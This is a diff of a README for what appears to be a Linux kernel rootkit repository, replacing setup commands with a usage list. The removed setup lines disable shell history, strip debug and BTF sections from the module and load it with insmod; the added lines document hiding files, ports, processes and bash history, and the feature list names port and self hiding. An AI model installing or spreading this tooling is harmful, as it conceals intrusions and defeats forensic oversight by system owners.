@@ -156,15 +156,16 @@ int main(int argc, char **argv) {
 - Port Hide
 - Self Hide
 
-## Linux Setup Command
+## Rootkit Usage
 
 ```bash
-unset HISTFILE; set +o history
-apt update && apt install -y build-essential linux-headers-$(uname -r)
-make
-strip --strip-debug -R .BTF linux_rootkit.ko
-insmod linux_rootkit.ko
-dmesg | tail -5
+hide file/flder     # file/folder
+hide :8000             # port
+hide @process_name     # process (comm)
+hide shell             # bash history off
+unhide file/folder/:port/@process             # same syntax
+hide                   # list
+hide clear             # user rules clear
 ```
 
 **Kernel Rootkit Source Code**
